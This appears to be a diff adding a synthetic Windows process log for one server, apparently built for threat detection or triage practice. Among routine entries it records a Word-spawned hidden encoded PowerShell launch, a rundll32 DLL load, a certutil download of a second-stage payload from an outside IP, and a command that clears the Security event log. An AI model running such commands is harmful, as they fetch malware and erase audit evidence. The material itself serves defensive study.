@@ -1,0 +1,28 @@
+2026-12-30T03:00:05Z host=WIN-SRV-16 user=j.patel pid=1823 parent=services.exe proc=SearchIndexer.exe signer=Microsoft status=OK project=ops-portal
+2026-12-30T03:00:37Z host=WIN-SRV-16 user=j.patel pid=1847 parent=explorer.exe proc=msedge.exe signer=Microsoft status=OK project=ops-portal
+2026-12-30T03:01:16Z host=WIN-SRV-16 user=j.patel pid=1886 parent=code.exe proc=python.exe signer=PythonSoftware status=OK project=ops-portal
+2026-12-30T03:01:52Z host=WIN-SRV-16 user=j.patel pid=1907 parent=explorer.exe proc=WINWORD.EXE signer=Microsoft status=OK project=ops-portal
+2026-12-30T03:02:25Z host=WIN-SRV-16 parent=services.exe proc=monitor_agent.exe signer=Internal msg="heartbeat ok"
+2026-12-30T03:03:03Z host=WIN-SRV-16 user=j.patel pid=1960 parent=explorer.exe proc=EXCEL.EXE signer=Microsoft status=OK project=ops-portal
+2026-12-30T03:03:37Z host=WIN-SRV-16 user=j.patel pid=1999 parent=explorer.exe proc=OneDrive.exe signer=Microsoft status=OK project=ops-portal
+2026-12-30T03:04:13Z host=WIN-SRV-16 user=j.patel pid=2020 parent=explorer.exe proc=WINWORD.EXE signer=Microsoft status=OK project=ops-portal
+2026-12-30T03:04:53Z host=WIN-SRV-16 user=j.patel pid=2052 parent=explorer.exe proc=code.exe signer=Microsoft status=OK project=ops-portal
+2026-12-30T03:05:27Z host=WIN-SRV-16 user=j.patel pid=2098 parent=explorer.exe proc=Teams.exe signer=Microsoft status=OK project=ops-portal
+2026-12-30T03:06:03Z host=WIN-SRV-16 user=j.patel pid=2128 parent=services.exe proc=MsMpEng.exe signer=Microsoft status=OK project=ops-portal
+2026-12-30T03:06:36Z host=WIN-SRV-16 parent=helpdesk_script.ps1 proc=whoami.exe signer=Microsoft args="/user"
+2026-12-30T03:07:15Z host=WIN-SRV-16 user=j.patel pid=2177 parent=explorer.exe proc=WINWORD.EXE signer=Microsoft status=OK project=ops-portal
+2026-12-30T03:07:53Z host=WIN-SRV-16 user=j.patel pid=2206 parent=explorer.exe proc=EXCEL.EXE signer=Microsoft status=OK project=ops-portal
+2026-12-30T03:08:24Z host=WIN-SRV-16 user=j.patel pid=2242 parent=explorer.exe proc=code.exe signer=Microsoft status=OK project=ops-portal
+2026-12-30T03:09:03Z host=WIN-SRV-16 user=j.patel pid=2283 parent=explorer.exe proc=EXCEL.EXE signer=Microsoft status=OK project=ops-portal
+2026-12-30T03:09:36Z host=WIN-SRV-16 parent=winword.exe proc=powershell.exe args="-nop -w hidden -enc <redacted_blob>"
+2026-12-30T03:10:12Z host=WIN-SRV-16 parent=powershell.exe proc=rundll32.exe args="C:\ProgramData\helper.dll,Start"
+2026-12-30T03:10:48Z host=WIN-SRV-16 parent=services.exe proc=monitor_agent.exe signer=Internal msg="heartbeat ok"
+2026-12-30T03:11:24Z host=WIN-SRV-16 parent=cmd.exe proc=certutil.exe args="-urlcache -split -f http://91.214.124.96/stage2.bin"
+2026-12-30T03:12:04Z host=WIN-SRV-16 user=j.patel pid=2440 parent=code.exe proc=python.exe signer=PythonSoftware status=OK project=ops-portal
+2026-12-30T03:12:36Z host=WIN-SRV-16 parent=cmd.exe proc=wevtutil.exe args="wevtutil cl Security"
+2026-12-30T03:13:12Z host=WIN-SRV-16 user=j.patel pid=2489 parent=explorer.exe proc=code.exe signer=Microsoft status=OK project=ops-portal
+2026-12-30T03:13:52Z host=WIN-SRV-16 user=j.patel pid=2522 parent=explorer.exe proc=msedge.exe signer=Microsoft status=OK project=ops-portal
+2026-12-30T03:14:24Z host=WIN-SRV-16 user=j.patel pid=2550 parent=services.exe proc=TiWorker.exe signer=Microsoft status=OK project=ops-portal
+2026-12-30T03:15:00Z host=WIN-SRV-16 parent=services.exe proc=monitor_agent.exe signer=Internal msg="heartbeat ok"
+2026-12-30T03:15:37Z host=WIN-SRV-16 user=j.patel pid=2616 parent=code.exe proc=node.exe signer=OpenJS status=OK project=ops-portal
+2026-12-30T03:16:15Z host=WIN-SRV-16 user=j.patel pid=2642 parent=services.exe proc=MsMpEng.exe signer=Microsoft status=OK project=ops-portal
